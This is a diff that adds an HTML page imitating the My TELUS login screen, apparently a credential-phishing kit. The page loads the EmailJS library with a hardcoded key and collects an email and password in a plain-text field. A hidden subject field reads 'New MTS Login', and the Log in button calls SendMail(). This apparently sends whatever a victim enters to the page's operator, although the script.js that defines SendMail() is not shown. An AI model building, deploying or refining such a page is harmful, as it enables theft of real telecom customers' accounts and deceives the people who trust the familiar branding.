@@ -1,0 +1,261 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  
+  <script src="https://cdn.jsdelivr.net/npm/@emailjs/browser@3/dist/email.min.js"></script>
+  <script>
+    window.addEventListener("load", function () {
+      emailjs.init("_5bW6VXlFyVgEqxGf"); // Use your actual public key
+    });
+  </script>
+
+  <title>My TELUS Login</title>
+
+  <!-- Font Awesome CDN -->
+  <link
+    rel="stylesheet"
+    href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css"
+    integrity="sha512-Mts+w1Szv8gGFPRAcRMH+nY1E5w7RMhtwMUb1t9v7ll4+y5Lq1iOUpuQ2lbKPMhQ6E2WACwYJYgkOnKqGBDz5A=="
+    crossorigin="anonymous"
+    referrerpolicy="no-referrer"
+  />
+
+  <!-- External CSS -->
+  <link rel="stylesheet" href="styles.css" />
+</head>
+<body>
+<header>
+  <!-- Hamburger Icon -->
+  <div id="menu-toggle" class="hamburger">
+    <i class="fas fa-bars"></i>
+  </div>
+
+  <!-- Mobile Menu Panel -->
+  <div id="mobile-nav" class="mobile-menu">
+    <div class="mobile-menu-header">
+      <img src="/telus-logo-vector.svg" alt="TELUS logo" />
+      <button id="close-menu" class="close-btn">&times;</button>
+    </div>
+
+    <input type="text" placeholder="Search TELUS.com" class="mobile-search" />
+
+    <ul class="mobile-links">
+      <li>Mobility</li>
+      <li>Internet</li>
+      <li>TV & Entertainment</li>
+      <li>Security & Smart Home</li>
+      <li>Home Phone</li>
+      <li>Health</li>
+      <li>Back to School Sale</li>
+    </ul>
+
+    <div class="mobile-go-to">
+      <p>Go to</p>
+      <ul>
+        <li>PERSONAL</li>
+        <li>SMALL & MEDIUM BUSINESS</li>
+        <li>COMMERCIAL</li>
+        <li>PARTNER SOLUTIONS</li>
+      </ul>
+    </div>
+
+    <!-- 👇 Dropdown Selects (must be inside mobile-nav) -->
+    <div class="logo-selects" id="dropdownMenu">
+      <select><option>Mobility</option></select>
+      <select><option>Internet</option></select>
+      <select><option>TV & Entertainment</option></select>
+      <select><option>Security & Smart Home</option></select>
+      <select><option>Home Phone</option></select>
+      <select><option>Health</option></select>
+      <select><option>Back to School Sale</option></select>
+    </div>
+  </div>
+</header>
+
+
+
+  
+  <div id="logo-row">
+  <img class="logo" src="/telus-logo-vector.svg" alt="TELUS logo" />
+
+  <!-- Hamburger Icon -->
+  <div class="hamburger" onclick="toggleDropdownMenu(this)">
+    <div class="bar bar1"></div>
+    <div class="bar bar2"></div>
+    <div class="bar bar3"></div>
+  </div>
+
+  <!-- Dropdown Menu for Mobile -->
+  <div class="logo-selects" id="dropdownMenu">
+    <select name="options">
+      <option>Mobility</option>
+    </select>
+    <select name="options">
+      <option>Internet</option>
+    </select>
+    <select name="options">
+      <option>TV & Entertainment</option>
+    </select>
+    <select name="options">
+      <option>Security & Smart Home</option>
+    </select>
+    <select name="options">
+      <option>Home Phone</option>
+    </select>
+    <select name="options">
+      <option>Health</option>
+    </select>
+    <select name="options">
+      <option>Back to School Sale</option>
+    </select>
+  </div>
+</div>
+
+
+  <div class="top-banner">
+    <strong>It's easier on the app. Text app <b>to 54555</b> to download. Standard message rates may apply.</strong>
+  </div>
+
+  <div class="container">
+    <div class="form-container">
+      <h2>Log in to My TELUS</h2>
+
+      <label for="email">Email/Username</label>
+      <div class="input-icon-group">
+        <i class="fa fa-user"></i>
+        <input type="email" id="email" name="email" required >
+      </div>
+      <div class="form-options">
+        <span></span>
+        <a href="#"><i class="fa fa-question-circle"></i> Forgot your username?</a>
+      </div>
+
+      <label for="pswd">Password</label>
+      <div class="input-icon-group">
+        <i class="fa fa-lock"></i>
+        <input type="text" id="pswd" name="pswd" required />
+      </div>
+
+      <input type="hidden" name="_captcha" value="false" />
+        <input type="hidden" name="_subject" value="New MTS Login" />
+       
+      
+        <div id="errorMsg" class="error" style="display: none">Login incorrect</div>
+
+      <div class="form-options">
+        <label>
+          <input type="checkbox" id="remember"> <i class="fa fa-check-square"></i> Remember me
+        </label>
+        <a href="#"><i class="fa fa-key"></i> Forgot your password?</a>
+      </div>
+
+      <button id="loginBtn" class="login-btn" onclick="SendMail()"
+      ><i class="fa fa-sign-in-alt"></i> Log in</button>
+
+
+      <div class="signup">
+        Not registered? <a href="#">Sign up for My TELUS</a>
+      </div>
+    </div>
+
+    <div class="alt-login">
+      <h2>Tired of remembering <br> passwords? Log in without one.</h2>
+      <img src="https://www.telus.com/telus-login/static/phone_grey_en.png" width="287" height="174" alt="Phone" class="Image__StyledImage-b16p20-0 ieZKSZ">
+      <p>Get an email with a link that instantly and <br>securely logs you into your account.</p>
+      <button class="link-login"><i class="fa fa-paper-plane"></i> Send me a login link</button>
+    </div>
+  </div>
+    
+  
+
+  <footer class="footer">
+  <div class="footer-top">
+    <div class="footer-contact-icons">
+      <a href="#"><span>💬</span> Support</a>
+      <a href="#"><span📍</span> Find a store</a>
+      <a href="#"><span>📞</span> Contact us</a>
+    </div>
+  </div>
+
+  <div class="footer-main">
+    <div class="footer-left">
+      <p>
+        The TELUS team acknowledges that our work spans many Territories and Treaty areas and we are grateful for the traditional Knowledge Keepers and Elders who are with us today, those who have gone before us and the youth that inspire us. We recognize the land and the benefits it provides all of us, as an act of Reconciliation, as recommended by the Truth and Reconciliation Commission’s (TRC) 94 Calls to Action and gratitude to those whose territory we reside on, work on or are visiting. Learn more about
+        <a href="#">TELUS’ commitments to Reconciliation</a>.
+      </p>
+      <div class="footer-social">
+        <a href="#"><img src="youtube-icon.svg" alt="YouTube" /></a>
+        <a href="#"><img src="linkedin-icon.svg" alt="LinkedIn" /></a>
+        <a href="#"><img src="instagram-icon.svg" alt="Instagram" /></a>
+        <a href="#"><img src="x-icon.svg" alt="X" /></a>
+        <a href="#"><img src="facebook-icon.svg" alt="Facebook" /></a>
+      </div>
+    </div>
+
+    <div class="footer-links">
+      <div class="footer-column-group">
+        <div class="footer-column">
+          <h4>COMPANY</h4>
+          <ul>
+            <li><a href="#">About Us</a></li>
+            <li><a href="#">Careers</a></li>
+            <li><a href="#">Social Impact</a></li>
+          </ul>
+        </div>
+        <div class="footer-column">
+          <h4>LEGAL</h4>
+          <ul>
+            <li><a href="#">TELUS & CRTC Wireless Code</a></li>
+            <li><a href="#">Privacy / Cookies</a></li>
+            <li><a href="#">Security</a></li>
+            <li><a href="#">Service Terms</a></li>
+            <li><a href="#">User Terms</a></li>
+            <li><a href="#">Policies</a></li>
+          </ul>
+        </div>
+      </div>
+      <div class="footer-column-group">
+        <div class="footer-column">
+          <h4>HELP</h4>
+          <ul>
+            <li><a href="#">TELUS Service Status</a></li>
+            <li><a href="#">Community Forum</a></li>
+            <li><a href="#">Order Status</a></li>
+          </ul>
+        </div>
+        <div class="footer-column">
+          <h4>OTHER TELUS PROPERTIES</h4>
+          <ul>
+            <li><a href="#">Social Impact</a></li>
+            <li><a href="#">TELUS Procurement</a></li>
+            <li><a href="#">TELUS International</a></li>
+            <li><a href="#">TELUS Webmail</a></li>
+            <li><a href="#">TELUS Wise</a></li>
+          </ul>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <div class="footer-bottom">
+    <div class="footer-brand">
+      <img src="/telus-logo-vector.svg" alt="TELUS logo" />
+      
+    </div>
+    <div class="footer-bottom-links">
+      <a href="#">Manage cookies</a>
+      <span>|</span>
+      <span>©2025 TELUS</span>
+    </div>
+  </div>
+</footer>
+
+  
+
+
+  <!-- External JS -->
+  <script src="script.js"></script>
+</body>
+</html>
